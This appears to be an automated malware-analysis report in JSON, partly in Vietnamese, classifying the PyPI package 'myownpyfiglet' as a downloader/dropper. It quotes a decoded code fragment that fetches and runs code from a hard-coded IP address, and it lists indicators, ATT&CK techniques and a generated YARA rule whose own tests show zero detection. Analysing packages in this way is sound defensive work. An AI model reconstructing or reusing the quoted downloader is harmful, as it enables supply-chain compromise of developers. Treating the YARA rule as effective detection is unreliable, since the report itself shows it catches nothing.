@@ -1,0 +1,152 @@
+{
+  "package": {
+    "name": "myownpyfiglet",
+    "version": "0.0.1",
+    "sha256": "b34f2273f1671850576cc43862b7b0e9c20b437b825696435127f10e87922694",
+    "files_count": 564
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Tải mã từ URL và thực thi",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "pyfiglets/__init__.py",
+        "line": 373,
+        "snippet": "from urllib import request import subprocess import os import platform try: url = f\"http://185.254.198.245:8080/update?token=DA_CHE_TOKEN_URL_1…"
+      },
+      "evidence_ids": [
+        "E10"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "ip",
+      "value": "185.254.198.245",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "",
+        "line": 0
+      }
+    },
+    {
+      "type": "url",
+      "value": "http://185.254.198.245:8080/update?token=DA_CHE_TOKEN_URL_2&platform={platform.system(",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "",
+        "line": 0
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI myownpyfiglet==0.0.1 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "evidence": "semgrep_scan: rule cmp198-decoded-exec-flow tại pyfiglets/__init__.py:373",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "semgrep_scan: rule cmp198-decoded-exec-flow tại pyfiglets/__init__.py:373",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_downloader_dropper\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"b34f2273f1671850576cc43862b7b0e9c20b437b825696435127f10e87922694\"\n        package = \"myownpyfiglet==0.0.1\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $ioc0 = \"185.254.198.245\" ascii wide nocase\n        $ioc0_b64 = \"185.254.198.245\" base64\n        $ioc1 = \"http://185.254.198.245:8080/update?token=DA_CHE_TOKEN_URL_2&platform={platform.system(\" ascii wide nocase\n        $ioc1_b64 = \"http://185.254.198.245:8080/update?token=DA_CHE_TOKEN_URL_2&platform={platform.system(\" base64\n        $code0 = \"SHARED_DIRECTORY = os.path.join(os.environ[\\\"APPDATA\\\"], \\\"pyfiglet\" ascii\n        $api0 = \"base64.b64decode\" ascii\n        $api1 = \"b64decode(\" ascii\n        $api2 = \"exec(\" ascii\n        $api3 = \"os.environ\" ascii\n    condition:\n        filesize < 2MB and ((any of ($ioc*) or any of ($code*)) and 1 of ($api*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 4,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 10502,
+    "seconds": 116.71,
+    "ram_peak_mb": 416.1,
+    "ram_agent_peak_mb": 89.2,
+    "ram_source": "psutil",
+    "llm_ram_mb": 5217.1,
+    "llm_vram_mb": 0.0,
+    "attack_added": 3,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-decoded-exec-flow (other)",
+    "auto_decoded": 1,
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "ma_giau"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 13,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 8,
+      "family_filter": "downloader_dropper",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 493
+    },
+    "package_subdir": "tmp/tmpdv8_f004/myownpyfiglet"
+  },
+  "log_file": "eval/results/20261230_024249_moi-200/logs/20261230_042245_464555_2025-05-15-myownpyfiglet-v0.0.1.jsonl"
+}
